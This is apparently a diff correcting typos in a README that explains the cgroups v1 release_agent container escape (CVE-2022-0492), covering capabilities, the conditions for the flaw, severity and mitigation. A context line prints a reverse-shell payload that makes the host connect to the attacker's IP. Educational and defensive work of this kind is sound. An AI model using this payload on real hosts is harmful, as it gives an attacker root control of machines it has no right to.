@@ -12,7 +12,7 @@ The attack exploits a vulnerability of the Control Groups v1 feature of the Linu
 1. [Control groups](#control-groups)
 2. [Containerization](#containerization)
 3. [Vulnerability](#vulnerability)
-4. [Mitigations](#mitigations)
+4. [Mitigation](#mitigation)
 5. [Reproducing the attack](#reproducing-the-attack)
 6. [References](#references)
 
@@ -21,7 +21,7 @@ Control groups are the workhorse of container solutions such as Docker, Firejail
 
 In contrast with virtualization, whereby a different kernel is run by a guest on top of (para-)virtualized hardware, containers use the host kernel for system calls, incurring in reduced resource overhead. Being part of the host OS process tree, containers provide a light-weight solution for isolating programs and their dependencies, as well as controlling resource utilization. At the same time, reduced isolation (vis-à-vis virtualized systems) implies that a compromised container may access directly the host kernel, with potential security implications for the host system, as well as for other containers running on it. The attack hereby reproduced exploits a vulnerability of the Linux kernel [prior to version 4.15](https://packetstorm.news/files/id/166444), as well as abuses a mechanism of [control groups v1](https://docs.kernel.org/admin-guide/cgroup-v1/cgroups.html) (now superseded by control groups v2 on most distributions, for instance [Debian GNU/Linux](https://www.debian.org/releases/bullseye/amd64/release-notes/ch-whats-new.en.html#cgroupv2) and [RedHat](https://docs.redhat.com/en/documentation/red_hat_enterprise_linux/9/html-single/9.5_release_notes/index#deprecated-functionalities-shells-and-command-line-tools)). Importantly, while nowadays most distributions are shipped with ```cgroups_v2```, version 1 is still available on hybrid systems for backward compatibility, as is for instance the default on Debian GNU/Linux up to Bullseye (currently oldstable).
 
-### Cgroups interface
+### CGroups interface
 
 The cgroups_v1 interface exposes several *group controllers*, each associated with a different resource type (e.g. cpu), via the virtual filesystem ```/sys/fs/cgroup```, allowing to control different types of resources by manipulating the virtual filesystem tree. Available controllers include:
 - cpuset
@@ -69,7 +69,7 @@ cgroup.clone_children  cgroup.procs           cgroup.sane_behavior   notify_on_r
 The above listing shows two important files, namely `notify_on_release` and `release_agent`, which are relevant to the exploit and whose operation is explained in the sequel.
 
 ### Release agent
-For traditional filesystems, the Linux kernel uses the ```inotify``` subsystem to inform applications about changes in files. Similarly, the cgroups_v1 hierarchy provides a mechanism called ```notify_on_release```, which allows to notify the system when a cgroup becomes empty. Specifically, the root directory in the control group contains a file named```release_agent``` with the path to an exectuable which is invoked by the host kernel whenever any child group becomes empty. If ```notify_on_release``` is set to ```1``` in at least one of the children groups, whenever the group is empty the binary listed in ```release_agent``` is run, e.g. to delete the now empty cgroup.
+For traditional filesystems, the Linux kernel uses the ```inotify``` subsystem to inform applications about changes in files. Similarly, the cgroups_v1 hierarchy provides a mechanism called ```notify_on_release```, which allows to notify the system when a cgroup becomes empty. Specifically, the root directory in the control group contains a file named```release_agent``` with the path to an executable which is invoked by the host kernel whenever any child group becomes empty. If ```notify_on_release``` is set to ```1``` in at least one of the children groups, whenever the group is empty the binary listed in ```release_agent``` is run, e.g. to delete the now empty cgroup.
 
 The attack hereby reproduced abuses the `release_agent` by pointing it to a malicious payload that is placed within the container, but executed by the root user in the host system when `notify_on_release` is triggered.
 
@@ -135,7 +135,7 @@ The last topic required to understand the attack is Linux *capabilities*. Capabi
 
 On POSIX operating systems, any user with `uid=0` and `gid=0` is considered root and thus enjoys root privileges on the host. By recalling that containers are effectively processes isolated by namespaces, whenever the `root` user on a container is mapped to `uid 0, gid 0` outside the container namespace, then the user has actual root capabilities on the host machine. Nevertheless, by restricting the capabilities of a container, the root user within the container can only perform certain privileged actions.
 
-It is important to note that, while it is in general best practicte to never map root users on containers to `uid 0` (or alternatively, applications inside containers should be run by non-privileged users), the default Docker configuration maps root to `uid 0`, and several container images available in online registers have `root` as their default user, making the presented attack viable in environments running the default Docker configuration.
+It is important to note that, while it is in general best practice to never map root users on containers to `uid 0` (or alternatively, applications inside containers should be run by non-privileged users), the default Docker configuration maps root to `uid 0`, and several container images available in online registers have `root` as their default user, making the presented attack viable in environments running the default Docker configuration.
 
 Upon starting a container, the docker daemon allows to control capabilities via the `--cap-add` and `--cap-drop` flags. In general, it is good practice to drop all capabilities from a container, and then manually add capabilities as required for the applications inside the container to run.
 
@@ -144,7 +144,7 @@ docker run --cap-drop=ALL --cap-add=CAP_CHOWN ....
 ```
 Finally, in addition to controlling capabilities, security of applications can be enforced via *security policies*, typically controlled by `seccomp`, `SELinux` or `AppArmor`. For instance, a container could be granted the `CAP_SYS_ADMIN` privilege, but the security policy might prevent the container user from running `mount` to manipulate the mount table, thus providing and additional layer of security.
 
-Having covered some of the important building blocks of containers, the next section presents the vulenrability of interest.
+Having covered some of the important building blocks of containers, the next section presents the vulnerability of interest.
 
 ## Vulnerability
 
@@ -153,7 +153,7 @@ The attack reproduced in this project abuses the `release_agent` mechanism of CG
 - The vulnerable host runs CGroups v1 (or CGroups v1 and v2 in hybrid mode)
 - The attacker has access to the `root` user on the container
 - The root user on the container is mapped to root on the vulnerable host
-- While the container is not required to run in `privileged` mode, the user on the container must be granded some capabilities, described below.
+- While the container is not required to run in `privileged` mode, the user on the container must be granted some capabilities, described below.
 - Finally, security policies must be disabled
 
 According to the [Linux capabilities man page](https://www.man7.org/linux/man-pages/man7/capabilities.7.html), the following capabilities are required in order to mount cgroups and override the `release_agent`:
@@ -240,7 +240,7 @@ Upon creating the new namespace, the Linux kernel vulnerability does not check w
 
 ### Interesting payloads
 
-Several interesting payloads can be injected in the host system via the `notify_on_release` mechanism. If the attacker has access to a public IP, a reverse shell can be used as payload, by instructing the host container to open a tcp connection toward's the attacker's IP:
+Several interesting payloads can be injected in the host system via the `notify_on_release` mechanism. If the attacker has access to a public IP, a reverse shell can be used as payload, by instructing the host container to open a tcp connection towards the attacker's IP:
 ```bash
 MALICIOUS_PAYLOAD='bash -i >& /dev/tcp/X.X.X.X/4321 0>&1'
 ```
@@ -261,9 +261,9 @@ umount /tmp/cgroup && rmdir /tmp/cgroup
 
 ### Severity
 
-At the time of discolure, CVE-2022-0492 was [assigned a severity of 7.8 (HIGH)](https://nvd.nist.gov/vuln/detail/CVE-2022-0492). While at the time of writing modern GNU/Linux distributions have switched to CGroups v2, older systems still run CGroups v1 in hybrid (compability) mode. Furthermore, while best practices recommend to run unprivileged containers whenever possible, certain application require `CAP_SYS_ADMIN` capabilities in order to function, and this should be enabled within the `secccomp` policy. A notable example is the [NVIDIA NSight profiler](https://docs.nvidia.com/nsight-systems/2024.5/ReleaseNotes/index.html), used to analyze CUDA applications.
+At the time of discosure, CVE-2022-0492 was [assigned a severity of 7.8 (HIGH)](https://nvd.nist.gov/vuln/detail/CVE-2022-0492). While at the time of writing modern GNU/Linux distributions have switched to CGroups v2, older systems still run CGroups v1 in hybrid (compatibility) mode. Furthermore, while best practices recommend to run unprivileged containers whenever possible, certain application require `CAP_SYS_ADMIN` capabilities in order to function, and this should be enabled within the `secccomp` policy. A notable example is the [NVIDIA NSight profiler](https://docs.nvidia.com/nsight-systems/2024.5/ReleaseNotes/index.html), used to analyze CUDA applications.
 
-## Mitigations
+## Mitigation
 
 The following steps provide protection against CVE-2022-0492:
 
